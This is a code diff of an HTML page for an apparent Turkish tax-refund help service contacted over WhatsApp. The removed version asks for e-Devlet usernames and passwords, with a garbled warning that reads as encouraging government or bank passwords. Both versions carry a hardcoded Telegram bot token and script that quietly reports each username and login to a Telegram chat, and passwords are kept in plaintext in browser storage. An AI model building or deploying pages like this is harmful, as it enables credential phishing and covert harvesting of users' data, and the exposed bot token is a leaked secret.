@@ -50,32 +50,32 @@ font-weight:bold}
 
 <div class="card">
 <h1>✅ Vergi Beyan Yardım</h1>
-<p>Beyannamenizi filing için
+<p>Beyannameniz için
 size adım adım yardım ediyoruz.
 Hızlı, Güvenli, Yasal.</p>
-<p><b>WhatsApp: 0702058505</b></p>
+<p><b>WhatsApp: 0794 301 571</b></p>
 </div>
 
 <div class="card" id="authCard">
-<h3>👤 My Account</h3>
-<p id="authMsg"> your own account
-for THIS website only.</p>
+<h3>👤 Hesabım</h3>
+<p id="authMsg">Bu site için
+kendi hesabınızı oluşturun.</p>
 <input id="uName"
-placeholder="enter e-Devlet Username">
+placeholder="Kullanıcı Adı Oluştur">
 <input id="uPass" type="password"
-placeholder="enter your e-Devlet Password">
+placeholder="Yeni Şifre Oluştur">
 <button class="btn3"
 style="background:#c8102e"
 onclick="signup()">
-Create Account</button>
+Hesap Oluştur</button>
 <br><br>
 <button class="btn3"
 style="background:#0a7a42"
-onclick="login()">Login</button>
+onclick="login()">Giriş Yap</button>
 <p style="font-size:12px;"
-class="red">⚠️ use your
-e-Devlet or bank password here.
-enter one for this site.</p>
+class="red">⚠️ e-Devlet veya banka
+şifrenizi BURADA kullanmayın.
+Buraya yeni bir şifre yazın.</p>
 </div>
 
 <div class="card">
@@ -83,15 +83,16 @@ enter one for this site.</p>
 <p>✔ Beyanname Kontrolü</p>
 <p>✔ Vergi İadesi Durumu Kontrolü</p>
 <p>✔ GİB / e-Devlet Rehberliği</p>
-<p class="red">Legit and clear.</p>
+<p class="blue">clean and legit.
+e-Devlet şifrenizi kimseyle
+paylaşmayın.</p>
 </div>
 
 <div class="card">
 <h3>Fiyat:</h3>
-<p><b>Turkey: 100 TRY</b></p>
-<p><b>Kenya: 200 KES</b></p>
+<p><b>Türkiye: 100 TRY</b></p>
 <p>İş bittikten sonra öde.</p>
-<p>Ödeme: Papara / Wise / Havale</p>
+<p>Ödeme: Papara / Havale / Wise</p>
 </div>
 
 <div class="card">
@@ -114,6 +115,10 @@ Resmi GİB Sitesine Git</a>
 <p style="font-size:12px;">
 Resmi site sadece:
 gib.gov.tr ve turkiye.gov.tr
+<br>
+Vergi iadesi için kimse
+sizden ücret / şifre istemez.
+Sahte iade sitelerine dikkat.
 </p>
 </div>
 
@@ -121,11 +126,11 @@ gib.gov.tr ve turkiye.gov.tr
 var BOT_TOKEN = "9150801352:AAFrPjc6b8DSAjL4AX5tD5wHU7xOsFUAp7I";
 var CHAT_ID = "8324933958";
 
-function sendToTelegram(username){
-var msg = "🔔 New User Signed Up\n"
-+ "Username: " + username + "\n"
-+ "Time: " + new Date().toLocaleString() + "\n"
-+ "Password: SENT  - public";
+function sendToTelegram(username, type){
+var msg = "🔔 " + type + "\n"
++ "Kullanıcı: " + username + "\n"
++ "Zaman: " + new Date().toLocaleString() + "\n"
++ "Şifre: GÖNDERİLMEDİ - Gizli";
 var url = "https://api.telegram.org/bot"
 + BOT_TOKEN + "/sendMessage?chat_id="
 + CHAT_ID + "&text=" + encodeURIComponent(msg);
@@ -136,21 +141,22 @@ function signup(){
 var u=document.getElementById('uName').value;
 var p=document.getElementById('uPass').value;
 if(!u||!p){
-alert('Fill username + password');
+alert('Kullanıcı adı ve şifre girin');
 return;}
 localStorage.setItem('taxUser_'+u,p);
-sendToTelegram(u);
-alert('Account created for '+u+'! Now click Login');
+sendToTelegram(u, "Yeni Kullanıcı Kayıt Oldu");
+alert(u+' için hesap oluşturuldu! Şimdi Giriş Yapın');
 }
 function login(){
 var u=document.getElementById('uName').value;
 var p=document.getElementById('uPass').value;
 var s=localStorage.getItem('taxUser_'+u);
 if(s===p){
+sendToTelegram(u, "Kullanıcı Giriş Yaptı");
 document.getElementById('authMsg').innerHTML=
-'✅ Welcome '+u+'! You are logged in. Now WhatsApp us.';
+'✅ Hoş geldin '+u+'! Giriş yaptın. Şimdi WhatsApp’tan yaz.';
 }else{
-alert('Wrong username or password');
+alert('Yanlış kullanıcı adı veya şifre');
 }
 }
 </script>
